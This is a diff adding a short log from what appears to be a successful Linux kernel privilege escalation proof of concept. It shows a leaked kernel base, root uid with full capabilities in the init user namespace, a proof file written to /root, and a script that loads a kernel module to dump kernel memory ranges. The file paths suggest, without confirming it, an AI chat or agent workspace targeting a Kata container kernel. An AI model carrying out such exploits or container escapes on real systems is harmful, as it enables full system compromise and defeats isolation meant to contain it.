@@ -1,0 +1,14 @@
+[*] BASE=0xffffffff81000000
+[+] 第 1 次提权成功
+[+] back in userspace: uid=0 euid=0
+[+] /root/lpe_proof written, uid=0 in init userns
+uid=0(root) gid=0(root) groups=0(root)
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+NoNewPrivs:	0
+[*] CMD: /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/secdump.sh hpvs_030507 /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/logs/sec_hpvs.bin
+区间数: 40
+wrote /tmp/sd.ko  3552 bytes  code=1289  target=0xffffffffc022f000
+ranges=40 total_out=0xa9000 首段=0xffffffffc022f000+0x2000
+Killed
